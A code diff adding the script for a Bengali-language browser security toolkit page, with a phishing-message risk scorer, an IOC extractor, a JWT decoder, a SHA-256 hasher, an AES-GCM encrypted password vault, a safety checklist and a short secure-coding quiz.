+      if(/(otp|ওটিপি|pin|পিন|ব্লক|জরুরি)/i.test(v)){sc+=35;reasons.push('OTP/জরুরি চাপ');}
+      THREATS.forEach(([n,,sev,p])=>{const rx=rxSafe(p);if(rx&&rx.test(v)){sc+=(sev==='Critical'?35:20);reasons.push(n);}});
+      if(/code|c\+\+|python|html|script/i.test(v))go='code';
+      sc=Math.min(100,sc);
+      $('ph-out').innerHTML=`<span class="pill-${sc>=60?'bad':sc>=25?'warn':'ok'} px-2.5 py-1 rounded font-bold">ঝুঁকি ${sc}/100</span> <span class="ml-2">${esc(reasons.join(', ')||'নিরাপদ')}</span><div class="mt-2"><button onclick="document.querySelector('[data-t=${go}]').click()" class="sec px-3 py-1.5 rounded-lg">সংশ্লিষ্ট ট্যাবে যান →</button></div>`;
+    };
+
+    // IOC, JWT & SHA-256
+    const entropy = s => {const m={};for(const c of s)m[c]=(m[c]||0)+1;return Object.values(m).reduce((a,n)=>{const p=n/s.length;return a-p*Math.log2(p)},0).toFixed(2)};
+    $('ioc-clr').onclick=()=>{$('ioc-out').textContent='কাটা হয়েছে।'};
+    $('ioc-run').onclick=()=>{
+      const t=$('ioc-in').value||'';
+      const ips=[...new Set(t.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/g)||[])];
+      const domains=[...new Set(t.match(/\b[a-z0-9-]+(?:\.[a-z0-9-]+)+\b/gi)||[])];
+      const emails=[...new Set(t.match(/\b[\w.+-]+@[\w-]+\.[\w.-]+\b/g)||[])];
+      $('ioc-out').innerHTML=`Entropy: <b>${entropy(t)}</b><br>IPs: ${esc(ips.join(', ')||'—')}<br>Domains: ${esc(domains.join(', ')||'—')}<br>Emails: ${esc(emails.join(', ')||'—')}`;
+    };
+    $('jwt-clr').onclick=()=>{$('jwt-out').textContent='কাটা হয়েছে।'};
+    $('jwt-run').onclick=()=>{
+      const tok=$('jwt-in').value.trim().split('.'); if(tok.length<2)return $('jwt-out').textContent='বৈধ JWT নয়।';
+      try{const dec=p=>JSON.parse(atob(p.replace(/-/g,'+').replace(/_/g,'/')));$('jwt-out').textContent=JSON.stringify({header:dec(tok[0]),payload:dec(tok[1])},null,2)}catch{ $('jwt-out').textContent='Decode ব্যর্থ।' }
+    };
+    $('sha-run').onclick=async()=>{const b=await crypto.subtle.digest('SHA-256',new TextEncoder().encode($('jwt-in').value||''));$('jwt-out').textContent='SHA-256: '+Array.from(new Uint8Array(b)).map(x=>x.toString(16).padStart(2,'0')).join('')};
+
+    // Vault, Checklist & Quiz
+    async function key(p,s){const km=await crypto.subtle.importKey('raw',new TextEncoder().encode(p),'PBKDF2',false,['deriveKey']);return crypto.subtle.deriveKey({name:'PBKDF2',salt:s,iterations:150000,hash:'SHA-256'},km,{name:'AES-GCM',length:256},false,['encrypt','decrypt'])}
+    let vt=null;
+    $('v-clr').onclick=()=>{$('v-out').textContent='কাটা হয়েছে।'};
+    $('v-save').onclick=async()=>{const m=$('vm').value,s=$('vs').value.trim(),p=$('vp').value;if(!m||!s||!p)return toast('সব ঘর দিন।');const salt=crypto.getRandomValues(new Uint8Array(16)),iv=crypto.getRandomValues(new Uint8Array(12));const ct=await crypto.subtle.encrypt({name:'AES-GCM',iv},await key(m,salt),new TextEncoder().encode(JSON.stringify({s,p})));const b64=u=>btoa(String.fromCharCode(...new Uint8Array(u)));const l=rd(K.vault,[]);l.unshift({salt:b64(salt),iv:b64(iv),ct:b64(ct)});wr(K.vault,l);$('v-out').textContent=`সংরক্ষিত (${l.length})`};
+    $('v-open').onclick=async()=>{const m=$('vm').value;if(!m)return toast('Passphrase দিন।');const b=s=>Uint8Array.from(atob(s),c=>c.charCodeAt(0));const out=[];for(const it of rd(K.vault,[])){try{const pt=await crypto.subtle.decrypt({name:'AES-GCM',iv:b(it.iv)},await key(m,b(it.salt)),b(it.ct));const o=JSON.parse(new TextDecoder().decode(pt));out.push(`${o.s}: ${o.p}`)}catch{out.push('Wrong Key')}};$('v-out').innerHTML=out.map(x=>`<div class="cursor-pointer" onclick="navigator.clipboard?.writeText(this.textContent)">${esc(x)}</div>`).join('')||'খালি';clearTimeout(vt);vt=setTimeout(()=>{$('v-out').textContent='Auto-Locked (20s)';$('vm').value=''},20000)};
+    $('v-exp').onclick=()=>dl('vault-backup.json','application/json',JSON.stringify({vault:rd(K.vault,[]),rules:getRules()},null,2));
+
+    const CHK=['2FA চালু','আলাদা পাসওয়ার্ড','অটো-আপডেট','অপরিচিত লিংক এড়ানো','ব্যাকআপ আছে','VPN/HTTPS'];
+    const renderChk=()=>{const st=rd(K.chk,[]);const pct=Math.round((st.filter(Boolean).length/CHK.length)*100);$('ov-score').textContent=pct+'%';$('chk-box').innerHTML=CHK.map((c,i)=>`<label class="sub rounded-lg p-2 flex gap-2 cursor-pointer"><input type="checkbox" data-c="${i}" ${st[i]?'checked':''}/><span>${esc(c)}</span></label>`).join('');$('chk-box').querySelectorAll('[data-c]').forEach(cb=>cb.onchange=()=>{const n=rd(K.chk,[]);n[+cb.dataset.c]=cb.checked;wr(K.chk,n);renderChk()})};
+    $('chk-rst').onclick=()=>{localStorage.removeItem(K.chk);renderChk()};
+    const QZ=[['strcpy-এর বিকল্প?',['strncpy','gets'],0],['pickle.loads ঝুঁকি?',['Deserialization','CSS'],0],['Punycode কী?',['xn--','HTTPS'],0]];
+    $('qz-box').innerHTML=QZ.map((q,i)=>`<div><b>${q[0]}</b> ${q[1].map((o,j)=>`<button type="button" class="sec px-2 py-0.5 rounded ml-1" onclick="toast(${j===q[2]}?'সঠিক!':'ভুল!')">${o}</button>`).join('')}</div>`).join('');
+
+    applyTheme(rd(K.theme,'dark')); openTab(rd(K.tab,'overview')); renderRules(); renderChk();
   })();
   </script>
 </body>
